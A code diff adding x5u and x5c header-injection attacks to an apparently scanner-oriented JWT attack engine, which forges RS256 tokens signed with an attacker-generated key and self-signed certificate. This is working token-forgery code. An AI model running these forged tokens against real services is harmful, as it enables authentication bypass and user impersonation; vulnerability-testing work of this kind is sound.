@@ -68,8 +68,12 @@ from utils.jwt_utils import (
     base64url_encode,
     decode_jwt,
     encode_jwt,
+    encode_jwt_rsa,
+    generate_rsa_private_key,
+    generate_self_signed_cert_der,
     psychic_signature_segment,
     verify_hmac_secret,
+    x5c_header_value,
 )
 from utils.safe_mode import SAFE_METHODS
 
@@ -98,6 +102,8 @@ _ATTACK_TYPE_TO_CATEGORY: dict[AttackType, str] = {
     AttackType.KID_INJECTION: "JWT_KID_INJECTION",
     AttackType.JWKS_SPOOF: "JWT_JWKS_SPOOF",
     AttackType.INLINE_JWKS: "JWT_INLINE_JWKS",
+    AttackType.X5U_INJECTION: "JWT_X5U_INJECTION",
+    AttackType.X5C_INJECTION: "JWT_X5C_INJECTION",
     AttackType.PRIVILEGE_ESCALATION: "JWT_PRIVILEGE_ESCALATION",
     AttackType.USER_IMPERSONATION: "JWT_USER_IMPERSONATION",
     AttackType.EXPIRATION_BYPASS: "JWT_EXPIRATION_BYPASS",
@@ -561,6 +567,8 @@ class JWTAttackEngine:
             AttackType.KID_INJECTION: self._generate_kid_injection,
             AttackType.JWKS_SPOOF: self._generate_jwks_spoof,
             AttackType.INLINE_JWKS: self._generate_inline_jwks,
+            AttackType.X5U_INJECTION: self._generate_x5u_injection,
+            AttackType.X5C_INJECTION: self._generate_x5c_injection,
             AttackType.PRIVILEGE_ESCALATION: self._generate_privilege_escalation,
             AttackType.USER_IMPERSONATION: self._generate_user_impersonation,
             AttackType.EXPIRATION_BYPASS: self._generate_expiration_bypass,
@@ -774,6 +782,52 @@ class JWTAttackEngine:
                     "inline jwks encode failed", kid=jwk.get("kid", "unknown"), error=str(e)
                 )
         return tokens
+
+    def _generate_x5u_injection(self) -> list[str]:
+        """X5U_INJECTION: ``x5u`` header pointing to an attacker-controlled cert.
+
+        Generates a fresh attacker RSA key, RS256-signs the original payload
+        with it, and sets ``x5u`` to each attacker-controlled URL. A server that
+        fetches the ``x5u`` cert and verifies against it (instead of pinning its
+        own key) accepts the attacker-signed token — the acceptance confirms the
+        flaw and cannot be a false positive (the real key never signed this).
+        """
+        attacker_key = generate_rsa_private_key()
+        payload = self._base_payload()
+        tokens: list[str] = []
+        for url in _JWKS_SPOOF_URLS:
+            header = self._base_header()
+            header["alg"] = "RS256"
+            header["x5u"] = url
+            try:
+                tokens.append(encode_jwt_rsa(header, payload, attacker_key))
+            except Exception as e:
+                self.logger.debug("x5u injection encode failed", url=url, error=str(e))
+        return tokens
+
+    def _generate_x5c_injection(self) -> list[str]:
+        """X5C_INJECTION: embed an attacker self-signed cert chain in ``x5c``.
+
+        Generates a fresh attacker RSA key + self-signed certificate, embeds the
+        base64 DER cert in the ``x5c`` header array, and RS256-signs with the
+        matching attacker key. A server that trusts the embedded ``x5c`` chain
+        without validating it against a trust store accepts the forged token.
+        """
+        attacker_key = generate_rsa_private_key()
+        try:
+            cert_der = generate_self_signed_cert_der(attacker_key)
+        except Exception as e:
+            self.logger.debug("x5c cert generation failed", error=str(e))
+            return []
+        payload = self._base_payload()
+        header = self._base_header()
+        header["alg"] = "RS256"
+        header["x5c"] = [x5c_header_value(cert_der)]
+        try:
+            return [encode_jwt_rsa(header, payload, attacker_key)]
+        except Exception as e:
+            self.logger.debug("x5c injection encode failed", error=str(e))
+            return []
 
     def _generate_privilege_escalation(self) -> list[str]:
         """PRIVILEGE_ESCALATION: elevate role claims, signed with the real key."""
